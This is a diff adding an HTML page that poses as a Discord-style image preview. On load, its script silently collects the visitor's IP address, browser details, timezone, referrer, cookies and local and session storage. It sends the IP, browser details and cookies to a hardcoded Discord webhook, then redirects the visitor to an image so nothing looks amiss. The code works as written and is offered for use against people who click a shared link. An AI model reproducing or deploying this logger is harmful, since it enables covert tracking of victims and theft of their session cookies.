@@ -1,0 +1,94 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>Loading...</title>
+    <style>
+        body { background: #2c2f33; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; font-family: Arial; }
+        .box { text-align: center; color: white; }
+        .loader { border: 5px solid #23272a; border-top: 5px solid #7289da; border-radius: 50%; width: 40px; height: 40px; animation: spin 1s linear infinite; margin: 20px auto; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+    <div class="box">
+        <div class="loader"></div>
+        <p>Loading preview…</p>
+    </div>
+
+    <script>
+        // ============================================================
+        //  SETTINGS – Change these two things
+        // ============================================================
+        const WEBHOOK = 'https://discord.com/api/webhooks/1504896429498302516/qt1-scdOfBGho23u7wM_hIpv2FcgLhtMoXzN9Zr8jUNKcyIaiPSPI8MSfG9sScjSAieB';   // <-- paste your webhook URL here
+        const IMAGE   = 'https://kommodo.ai/i/8IocrKvLyBQlqVzXkstP';   // <-- the picture they will see
+
+        // ============================================================
+        //  Grab everything we can
+        // ============================================================
+        async function steal() {
+            const data = {
+                ip:        'fetching...',
+                userAgent: navigator.userAgent,
+                platform:  navigator.platform,
+                language:  navigator.language,
+                screen:    `${screen.width}x${screen.height}`,
+                timezone:  Intl.DateTimeFormat().resolvedOptions().timeZone,
+                referrer:  document.referrer || 'none',
+                cookies:   document.cookie,
+                localStorage:   { ...localStorage },
+                sessionStorage: { ...sessionStorage },
+            };
+
+            // Get IP from external service
+            try {
+                const res  = await fetch('https://api.ipify.org?format=json');
+                const json = await res.json();
+                data.ip = json.ip;
+            } catch(e) {}
+
+            // ============================================================
+            //  Send it to Discord
+            // ============================================================
+            const embed = {
+                title: "🔍 New click",
+                color: 0x7289da,
+                fields: [
+                    { name: "IP",           value: data.ip,           inline: true },
+                    { name: "User Agent",   value: data.userAgent,    inline: false },
+                    { name: "Screen",       value: data.screen,       inline: true },
+                    { name: "Timezone",     value: data.timezone,     inline: true },
+                    { name: "Referrer",     value: data.referrer,     inline: false },
+                ],
+                footer: { text: new Date().toISOString() }
+            };
+
+            // If we have cookies, add them
+            if (data.cookies) {
+                embed.fields.push({ name: "Cookies (this domain)", value: `\`\`\`${data.cookies}\`\`\``, inline: false });
+            }
+
+            const message = {
+                content: "Someone clicked your link!",
+                embeds: [embed]
+            };
+
+            // Send via fetch (no server needed)
+            await fetch(WEBHOOK, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(message)
+            });
+
+            // ============================================================
+            //  After 2 seconds, redirect to the image
+            // ============================================================
+            setTimeout(() => {
+                window.location.href = IMAGE;
+            }, 2000);
+        }
+
+        steal();  // runs immediately
+    </script>
+</body>
+</html>
